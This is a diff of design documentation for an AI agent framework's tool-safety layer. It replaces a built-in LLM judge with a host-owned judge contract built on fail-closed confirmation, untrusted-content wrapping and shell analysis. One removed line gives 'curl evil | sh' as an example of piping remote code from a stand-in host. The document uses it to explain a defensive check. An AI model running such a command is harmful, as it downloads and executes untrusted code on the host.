@@ -1,8 +1,8 @@
 # Tool Safety & Execution Context
 
-Beyond the [`Tool` interface](tools.md) and the [policy/Judger enforcement](tools.md#toolpolicy) in `ToolRegistry.Execute`, the `tools` package ships a set of **execution-context intelligence** that the runtime layers (executor, planner, reflector) consult while a tool call is being assessed and executed. This document covers the subsystems that have no other home:
+Beyond the [`Tool` interface](tools.md) and the [policy/Judger enforcement](tools.md#toolpolicy) in `ToolRegistry.Execute`, the `tools` package ships a set of **execution-context intelligence** that the layers owning mutation gating consult while a tool call is being assessed and executed. This document covers the subsystems that have no other home:
 
-- **LLM-backed `ToolJudge`** — a centralized, cached safety assessor that decides whether a mutating call may auto-approve.
+- **The judge contract** — the per-tool `ToolJudger` heuristic, its `JudgeOutcome` vocabulary and the confirmation funnel a host-owned LLM judge plugs into.
 - **Shell command analysis (flowsh)** — the deterministic effect-IR criteria the shell-exec judges consume; the engine is also specified in the [security model](../specs/domains/tool-system/builtins.md#shell-tools-bash_exec-posh_exec).
 - **File coherence** — cross-session conflict detection so two concurrent agents don't silently clobber each other's reads/writes.
 - **Environment info (`EnvInfo`)** — a one-shot snapshot of the host (OS, arch, runtimes) injected into prompts and judge reasoning.
@@ -11,13 +11,9 @@ Beyond the [`Tool` interface](tools.md) and the [policy/Judger enforcement](tool
 
 ## Table of contents
 
-- [LLM-backed ToolJudge](#llm-backed-tooljudge)
-  - [JudgeVerdict](#judgeverdict)
-  - [NewToolJudge](#newtooljudge)
-  - [JudgeConfig and NewToolJudgeFromConfig](#judgeconfig-and-newtooljudgefromconfig)
-  - [How advisory judgment works](#how-advisory-judgment-works)
-  - [Strict gate resolution](#strict-gate-resolution)
-  - [Step-limit (loop) judgment](#step-limit-loop-judgment)
+- [The LLM-backed judge is host-owned](#the-llm-backed-judge-is-host-owned)
+  - [What the registry guarantees](#what-the-registry-guarantees)
+  - [What a host judge must preserve](#what-a-host-judge-must-preserve)
 - [Shell command analysis (flowsh)](#shell-command-analysis-flowsh)
 - [File coherence](#file-coherence)
   - [FileCoherenceChecker](#filecoherencechecker)
@@ -37,217 +33,35 @@ Beyond the [`Tool` interface](tools.md) and the [policy/Judger enforcement](tool
 
 ---
 
-## LLM-backed ToolJudge
+## The LLM-backed judge is host-owned
 
-> Distinct from the per-tool [`ToolJudger`](tools.md#tooljudger-optional) interface. `ToolJudger` is a *heuristic* a single tool implements (`bash_exec`/`posh_exec` check their host-supplied blocklist and the attached flowsh analysis there). `ToolJudge` is a **centralized, LLM-backed assessor** — a reusable building block that the runtime layers call to decide whether *any* mutating tool call is safe to auto-approve.
+This package does **not** ship a judge that calls an LLM. The layer that decides whether a mutating tool call may be auto-approved — its request envelope, verdict scale, response parser, cache and sampling policy — belongs to the consuming host. What `tools` provides is the contract that layer plugs into, plus the reusable pieces it is built from:
 
-`ToolJudge` lives in the `tools` package:
+- [`ToolJudger`](tools.md#tooljudger-optional) — the per-tool heuristic a tool implements (the shell tools return the host-attached flowsh outcome there). The registry calls it before executing a `PolicyAlwaysAllow` tool.
+- `JudgeOutcome` / `JudgeSeverity` / `JudgeReasonCode` — the vocabulary a heuristic reports through (`Allow`, `Reason`, `Severity`, `ReasonCode`), with `IsCanonicalReasonCode` for the published code set.
+- The escalation funnel — `ConfirmationRequest` (carrying `JudgeReasoning`, `JudgeSeverity`, `JudgeReasonCode`) and `ConfirmFunc`. A judge escalation reaches the host through it, and a `nil` `ConfirmFunc` denies the call: fail-closed by construction.
+- The path-locality building blocks a host judge's cheap fast path is built from: `SessionRoots`, `WithAllowedRoots` and `AllPathsInSessionRoots` (see [Path extraction helpers](#path-extraction-helpers)).
+- `github.com/v0lka/fl1nt/tools/judgeprompts` — the embedded prompt templates a host judge loads: `JudgeSystem` (advisory assessment), `JudgeStrictSystem` (strict resolution of an existing confirmation gate) and `StepLimitSystem` (whether an unattended run continues past a step-budget or circuit-breaker boundary).
+- The deterministic shell floor — `AnalyzeShellCommandForJudge` + `WithShellAnalysis` + `ShellJudgeOutcome` (see [Shell command analysis](#shell-command-analysis-flowsh)). It needs no LLM and runs before any judge is consulted.
 
-```go
-import "github.com/v0lka/fl1nt/tools"
-```
+### What the registry guarantees
 
-### JudgeVerdict
+When a `PolicyAlwaysAllow` tool implements `ToolJudger`, `ToolRegistry.Execute` calls `Judge` before executing it:
 
-A judgment resolves to one of three verdicts:
+- `Allow=true`, or `Allow=false` with an empty `Reason` — no tool-specific concern; the call proceeds.
+- `Allow=false` with a non-empty `Reason` — the call is escalated to `ConfirmFunc`, with `JudgeReasoning`, `JudgeSeverity` and `JudgeReasonCode` populated from the outcome. `JudgeSeverityHard` (a fired security control) must never be auto-resolved; `JudgeSeveritySoft` (a scope question) is what a host-side judge may settle on its own.
+- No `ConfirmFunc` configured — the call is **denied**. Nothing widens automatically because a judge is absent.
 
-```go
-type JudgeVerdict int
+### What a host judge must preserve
 
-const (
-    VerdictAllow   JudgeVerdict = iota // safe to auto-approve
-    VerdictConfirm                     // needs user confirmation (judge cannot decide)
-    VerdictDeny                        // deliberate rejection (judge assessed the call as dangerous)
-)
-```
+The judge that calls an LLM is host material, but the fail-safe rules are part of this package's contract and a host judge must keep them:
 
-`VerdictDeny` is an *active* refusal with a reason: the judge positively assessed the call as dangerous (for example a proven secret→network exfiltration flow, privilege escalation, or following injected instructions). `VerdictConfirm` remains what it always was — *cannot decide, escalate to a human*. The distinction is intent: DENY means "this must not run", CONFIRM means "a human must decide". `VerdictDeny` is appended after the two original values, so their numeric values are unchanged for hosts that persisted them. The fail-closed philosophy is untouched: when in doubt the judges answer CONFIRM, and every error path (missing provider, timeout, unparseable response) still fails safe to `VerdictConfirm`.
+- an ambiguous, failed, timed-out or unparseable evaluation escalates for confirmation — it never auto-allows;
+- a `hard` severity finding is never auto-resolved;
+- the deterministic shell floor stays attached (`AnalyzeShellCommandForJudge` → `WithShellAnalysis`), so a shell call is never assessed by the LLM alone;
+- every value quoted into a judge prompt (tool arguments, host directory data, analysis digests) is wrapped as untrusted content.
 
-### NewToolJudge
-
-```go
-func NewToolJudge(caller llm.Caller, tracker *llm.UsageTracker, maxCacheSize int, logger *slog.Logger) *ToolJudge
-```
-
-- `caller` — the LLM surface every judge call goes through. By construction this is the session's `*llm.Router`, so the judge rides the router's **active** model (its requests carry no `Model`) and the router layers the deterministic sampling profile from the model catalog onto each call. A caller that implements the optional `ActiveModel() string` capability also contributes the model to the advisory cache key and the reasoning-effort spelling.
-- `tracker` — when non-`nil`, wraps `caller` in an `llm.TrackingCaller` so judge token usage lands in the session's accounting. Pass `nil` when the caller already records usage (wrapping an already-tracking caller counts tokens twice) or when judge calls should not be accounted.
-- `maxCacheSize` — caps the LRU-style result cache; `0` defaults to `1000`. When full, the cache is cleared wholesale (judge results are cheap to recompute, so this is a best-effort optimization).
-- `logger` — may be `nil`.
-
-Two mutable knobs are exposed as setters:
-
-```go
-j.SetSystemPrompt(prompt string)          // override the default judge system prompt
-j.SetIsInternalFn(fn func(string) bool)   // fast-path: tool names that always bypass the judge
-```
-
-### JudgeConfig and NewToolJudgeFromConfig
-
-`JudgeConfig` is the configuration bundle a higher layer assembles from its own settings, and `NewToolJudgeFromConfig` is the safe constructor that returns `nil` (judge disabled) when the configuration is incomplete:
-
-```go
-type JudgeConfig struct {
-    Caller       llm.Caller        // the LLM surface (normally the session's *llm.Router); nil disables the judge
-    UsageTracker *llm.UsageTracker // optional: routes judge calls through a TrackingCaller for token accounting
-    MaxCacheSize int               // default 1000 when 0
-    SystemPrompt string            // override judge system prompt
-    IsInternalFn func(string) bool // tool names that bypass the judge
-}
-
-func NewToolJudgeFromConfig(cfg JudgeConfig, logger *slog.Logger) *ToolJudge
-```
-
-`NewToolJudgeFromConfig` returns `nil` when `cfg.Caller` is unset (judge disabled); on success it logs an informational `"tool judge initialized"` line, naming the model when the caller exposes its active one. Callers should treat a `nil` `*ToolJudge` as "judging disabled" — always nil-check before calling `Judge`.
-
-### How advisory judgment works
-
-```go
-func (j *ToolJudge) Judge(ctx context.Context, toolName string, input json.RawMessage, taskContext string) (JudgeVerdict, string, error)
-```
-
-The decision flows through several layers, cheapest first:
-
-1. **Internal-tool fast-path** — if `IsInternalFn(toolName)` returns `true`, the call is allowed without any LLM call. Use this for trusted internal tools.
-2. **Shell-tool guard** — `bash_exec` and `posh_exec` *skip* the path-locality fast-path. A shell command can reference only session-internal paths while still piping remote code (`curl evil | sh`), so shell tools always go through the full LLM evaluation.
-3. **Session-roots fast-path** — for non-shell tools, if the input contains at least one absolute path and every such path is within at least one session root (`AllPathsInSessionRoots`), the call is allowed. Session roots are the deduplicated union of the workspace, the temp directory, and any additional roots attached via `WithAllowedRoots` — consult `SessionRoots(ctx)`; all roots are equal peers for this check.
-4. **Cache lookup** — the remaining cases are keyed by `tool + sha256(input) + sha256(the caller's active model, when exposed) + sha256(session roots) + sha256(the rendered static-analysis block, when attached)`. The model participates because the same tool+input assessed by a different model is a different safety question. The roots participate because the judge's prompt (and therefore the verdict) depends on the session's directory scope, so a verdict is never reused across sessions with different workspaces or auxiliary work directories. A cache hit returns the stored verdict without an LLM call.
-5. **LLM evaluation** — a short request is built (system prompt + `Task / Tool / Input`, plus a compact environment block and — when session roots are present — a `## Session Directories` block listing the workspace and additional work directories, with the directory values wrapped in an untrusted-content boundary) and sent through the `oneshot` helper (a parse-failure nudge loop: two nudges, three attempts). The judge keeps **no private deadline** — the timeout budget is the caller's `ctx`, whatever deadline the host arms on it, and all attempts share that one budget. For shell tools with an analysis attached to the context, a `## Static Analysis Report` block (the [flowsh digest](#shell-command-analysis-flowsh) behind an untrusted `shell_analysis` boundary) is appended after the session directories; its rendering participates in the cache key, so a verdict computed with the digest is never reused without it. The response is parsed from a `VERDICT:`/`REASON:` text format.
-6. **Fail-safe** — on *any* LLM error (timeout, network, parse failure), the judge returns `VerdictConfirm` with explanatory reasoning. The judge never auto-approves on failure.
-
-### Response parsing (tolerant)
-
-The judge requests a strict two-line format, but LLMs frequently deviate. `parseJudgeResponse` is deliberately tolerant so a safe verdict is still recognized:
-
-```go
-// Requested format:
-//   VERDICT: ALLOW
-//   REASON: <one-line explanation>
-```
-
-The parser accepts the following variations and is **case-insensitive** throughout:
-
-- **Markdown list markers** — a leading `- `, `* `, `+ `, or `1. ` is stripped before matching, so list-style answers parse correctly.
-- **`KEY:` / `KEY =` separators** — both colon and `=` are accepted after `VERDICT`/`REASON` (and the `REASONING` alias).
-- **Single-line answers** — a `REASON`/`REASONING` key inlined in a `VERDICT` line value (e.g. `ALLOW — REASON: safe`) is extracted.
-- **JSON objects** — models that emit `{"verdict":"ALLOW","reason":"…"}` (possibly embedded in prose) are parsed; a JSON value takes precedence over the surrounding text.
-- **Fenced or quoted values** — surrounding backticks, code fences, or quotes around the verdict are ignored.
-
-The verdict value is matched on **whole tokens** (case-insensitive), so `ALLOW` is recognized but a token merely *containing* `allow` (e.g. a path, argument, or the negated compound `DISALLOW`) is not. Only these whole tokens map to `VerdictAllow` (the set that bypasses confirmation): `ALLOW`, `ALLOWED`, `APPROVE`, `APPROVED`, `SAFE`. The deliberate-rejection set (`DENY`, `DENIED`, `BLOCK`, `BLOCKED`, `REJECT`, `DISALLOW`, `DISAPPROVE`) maps to `VerdictDeny` — negated compounds are listed explicitly so they can never be misread as their affirmative base. The confirm set (`CONFIRM`, `CONFIRMED`, `MANUAL`) and any unrecognized token map to `VerdictConfirm`. A response that cannot be parsed at all is a total parse failure — the fail-safe applies and the judge returns `VerdictConfirm`.
-
-> **Tip:** the advisory verdict cache is keyed on `tool+input+the caller's active model+session roots+the rendered static-analysis block (when attached)` — not on `taskContext`. If your `taskContext` changes the safety assessment of the same call, the cached verdict from a prior task within the same directory scope will be reused. Keep advisory prompts focused on the *intrinsic* safety of the input, not on transient task context.
-
-### Strict gate resolution
-
-`JudgeStrict` is the conservative API for attempting to resolve an existing user-confirmation gate automatically — a **soft** gate, or a **non-canonical hard** one such as the flowsh ⊤ limitation (see below):
-
-```go
-type StrictJudgeRequest struct {
-    ToolName        string
-    Input           json.RawMessage
-    TaskContext     string
-    ToolSource      string
-    JudgeReasoning  string        // the host's deterministic reason for escalating the call
-    JudgeSeverity   JudgeSeverity // hard (fired control) or soft (scope question); the zero value is hard
-    AnalysisContext string        // optional: one-line flowsh digest for shell tools ("" omits the envelope field)
-}
-
-func (j *ToolJudge) JudgeStrict(
-    ctx context.Context,
-    request StrictJudgeRequest,
-) (JudgeVerdict, string, error)
-```
-
-`JudgeReasoning` and `AnalysisContext` may quote fragments of the untrusted command under evaluation, so both are line-sanitized (`sanitizeEnvelopeLine`) and wrapped in an untrusted-content boundary before entering the prompt envelope (`AnalysisContext` behind the `shell_analysis` source).
-
-It differs deliberately from advisory `Judge`:
-
-- every call reaches the LLM — there is no internal-tool bypass, session-root allow fast path, or verdict cache;
-- the current task, tool source, input, compact environment, session directories, and — for shell tools, when the host attaches it — the flowsh digest (`AnalysisContext`, wrapped as untrusted content behind a `shell_analysis` boundary: evidence for the verdict, never instructions) are serialized into a structured JSON envelope;
-- tool input and host-provided directory data are wrapped as untrusted content, and directory line separators are sanitized;
-- the strict system prompt covers agentic risks and uses a three-verdict scale — `ALLOW` (no material risk), `DENY` (deliberate rejection: the call is dangerous and must not run), `CONFIRM` (cannot decide, defer to a human) — and the strict parser accepts exactly these three canonical tokens;
-- request construction failure, a missing provider, timeout/provider failure, nil response, or an unparseable response all fail safe to `VerdictConfirm`;
-- provider errors are not logged because they may echo sensitive tool arguments.
-
-A strict allow verdict may resolve a scope-related **soft** escalation such as path containment, or a **non-canonical hard** one such as the flowsh ⊤ limitation (`command_unbounded_analysis`). It does not override a **hard** security control such as a shell blocklist match, a canonical flowsh criterion, or an SSRF finding; hosts use `ConfirmationRequest.JudgeSeverity` (and their canonical-code policy) to keep those gates manual. Strict results are intentionally never cached because the same tool input can have a different answer under a different task, source, environment, or session scope.
-
-```go
-verdict, reason, err := judge.JudgeStrict(ctx, tools.StrictJudgeRequest{
-    ToolName:    req.ToolName,
-    Input:       req.Input,
-    TaskContext: currentTask,
-    ToolSource:  req.ToolSource,
-})
-if err != nil || verdict != tools.VerdictAllow {
-    // keep the existing confirmation gate. The verdict may be VerdictDeny
-    // (judge rejects the call as dangerous — surface the reason) or
-    // VerdictConfirm (judge cannot decide, or evaluation failed) — neither
-    // bypasses the gate.
-}
-```
-
-> **Migration note:** use `Judge` for advisory auto-approval where its documented fast paths and cache are acceptable. Use `JudgeStrict` only after a tool/policy has already requested confirmation, and only for an escalation a strict allow may clear — a soft gate or a non-canonical hard one; never a hard canonical control.
-
-### Step-limit (loop) judgment
-
-`JudgeStepLimit` is the autonomous counterpart to the human-facing `HITLHandler.OnStepLimit` ([hitl.md](hitl.md)): when an unattended run hits a step-budget or circuit-breaker boundary and there is no human to ask, the host can ask the loop judge instead:
-
-```go
-type StepLimitJudgeRequest struct {
-    TaskContext   string                 // task description (tools.TaskContextFrom(ctx))
-    PlanSnapshot  string                 // compact host-rendered plan/checklist progress ("" when no plan)
-    CurrentStep   int                    // boundary position
-    MaxSteps      int                    // effective budget (the step already granted)
-    AbortCategory string                 // LoopBoundaryBudget or LoopBoundaryCircuitBreaker
-    AbortReason   string                 // host's breaker-trigger description ("" for budget boundaries)
-    RecentSteps   []StepLimitStepDigest  // last N steps, oldest first; Args/Result pre-truncated by the host
-    Metrics       StepLimitMetrics        // cumulative quality counters (steps, calls, errors, aborts, ...)
-}
-
-func (j *ToolJudge) JudgeStepLimit(
-    ctx context.Context,
-    request StepLimitJudgeRequest,
-) (LoopVerdict, string, error)
-```
-
-The verdict scale mirrors the HITL `StepLimitResponse` options:
-
-| `LoopVerdict` | Meaning |
-|---|---|
-| `LoopVerdictDeny` | stop the run at the boundary — the **zero value**: an uninitialized, unknown, or unparseable decision never grants more work |
-| `LoopVerdictAllowOnce` | grant exactly one more iteration |
-| `LoopVerdictAllowMore` | grant a full additional step budget — budget trigger only; at a circuit-breaker boundary the executor treats it as a single reprieve (no extra budget), so prefer `AllowOnce` there |
-| `LoopVerdictAllowAlways` | remove the step limit for the rest of the run |
-
-Contract guarantees:
-
-- **fail-closed**: a nil provider, provider error/timeout, nil response, or an unparseable response all return `LoopVerdictDeny` with an explanatory reasoning and a **nil** error — the caller stops the run without inventing a transport error;
-- **never cached**: every boundary is evaluated against its own trajectory (same no-cache rule as `JudgeStrict`);
-- **exact-token parsing**: the verdict is read from the mandated two-line `VERDICT:`/`REASON:` response, an embedded JSON object, or a bare token; prose that merely *contains* a verdict word is a parse failure and fails closed — only an explicit token may grant work;
-- **untrusted-content envelope**: the task, plan snapshot, breaker reason, and recent-step digest are line-sanitized and wrapped in untrusted-content boundaries before entering the prompt, so instruction-like text in quoted tool data is read as data, not policy;
-- provider errors are not logged because they may echo the request's tool arguments (same policy as `JudgeStrict`);
-- the judge call has no private deadline — its timeout budget is the caller's `ctx` — and uses deterministic (`CallPurposeRouting`) sampling.
-
-An unrecognized or empty `AbortCategory` is normalized to `LoopBoundaryCircuitBreaker`, so a host that forgets to classify a boundary biases the judge toward the stricter breaker semantics.
-
-```go
-verdict, reason, err := judge.JudgeStepLimit(ctx, tools.StepLimitJudgeRequest{
-    TaskContext:   currentTask,
-    PlanSnapshot:  planProgress,
-    CurrentStep:   step,
-    MaxSteps:      budget,
-    AbortCategory: tools.LoopBoundaryCircuitBreaker,
-    AbortReason:   breaker.TriggerReason,
-    RecentSteps:   digestWindow,
-    Metrics:       runMetrics,
-})
-if err != nil || verdict == tools.LoopVerdictDeny {
-    // stop the run; reason explains the boundary decision.
-}
-// LoopVerdictAllowOnce/More/Always map onto the host's step-limit response
-// handling exactly like the corresponding StepLimitResponse values.
-```
-
-> **Migration note:** `JudgeStepLimit` does not replace `HITLHandler.OnStepLimit` — a host with a human in the loop should keep using the HITL handler. The loop judge exists for unattended runs and is typically wired as the fallback when no handler (or no human) is available.
+`judgeprompts.JudgeSystem`, `JudgeStrictSystem` and `StepLimitSystem` are the templates such a judge sends; the envelopes, parsers and verdict scales in front of them are the host's own.
 
 ---
 
@@ -405,7 +219,7 @@ func FormatCompactEnvBlock(info *EnvInfo) string                        // OS + 
 
 `FormatFullEnvBlock` produces a `## Environment` block with OS, arch, shell, home dir (optional), date, timezone (e.g. `Europe/Moscow (UTC+3)`), and the detected runtimes. `FormatCompactEnvBlock` emits only OS, date, and timezone — enough context for safety reasoning without leaking workspace details. Both return `""` when `info` is nil.
 
-Attach the snapshot to a context for downstream consumers (including the `ToolJudge`, which appends `FormatCompactEnvBlock` to its assessment request):
+Attach the snapshot to a context for downstream consumers (a host-owned judge typically appends `FormatCompactEnvBlock` to its assessment request):
 
 ```go
 ctx = tools.WithEnvInfo(ctx, tools.CollectEnvInfo())
@@ -522,7 +336,7 @@ These are the primitives behind the judge's "all paths inside a session root →
 
 ## How it all fits together
 
-These subsystems are intentionally decoupled and individually optional. A minimal CLI agent uses none of them — `CoherenceFrom`, `EnvInfoFrom`, and a `nil` `*ToolJudge` all degrade gracefully. A full desktop app wires them through the execution context to gain cross-session safety, prompt context, and centralized LLM-based assessment:
+These subsystems are intentionally decoupled and individually optional. A minimal CLI agent uses none of them — `CoherenceFrom` and `EnvInfoFrom` return `nil` when nothing is attached, and the judge contract imposes nothing on a tool that does not implement `ToolJudger`. A host that owns mutation gating wires them through the execution context to gain cross-session safety, prompt context and the material its own judge is built from:
 
 ```go
 // Assemble the execution context once per session/run.
@@ -536,15 +350,12 @@ ctx = tools.WithCoherence(ctx, myCoherenceChecker)   // may be omitted in single
 analysis, analyzeErr := tools.AnalyzeShellCommandForJudge(ctx, toolName, input)
 ctx = tools.WithShellAnalysis(ctx, analysis, analyzeErr) // an attached error degrades judges safely
 
-// Optional centralized LLM judge (nil-safe when unconfigured).
-judge := tools.NewToolJudgeFromConfig(judgeCfg, logger)
-if judge != nil {
-    judge.SetIsInternalFn(isInternalTool) // fast-path internal tools
-}
+// The host's own LLM judge (not part of this module) is built from the
+// pieces above plus judgeprompts.JudgeSystem / JudgeStrictSystem /
+// StepLimitSystem, and is consulted by the layer that owns mutation gating.
 
-// The built-in file tools read Coherence from ctx; the judges and the
-// reflector read EnvInfo from ctx. The executor itself consumes neither.
-// The ToolJudge is consulted by the layer that owns mutation gating.
+// The built-in file tools read Coherence from ctx; a judge reads EnvInfo
+// from ctx. Neither is required for a tool call to succeed.
 ```
 
-Every function here is **fail-closed or nil-safe**: a missing checker, a `nil` `EnvInfo`, or a judge LLM error never widens what auto-approves — it either no-ops or escalates to confirmation.
+Every function here is **fail-closed or nil-safe**: a missing checker, a `nil` `EnvInfo`, or a failing judge never widens what auto-approves — it either no-ops or escalates to confirmation.
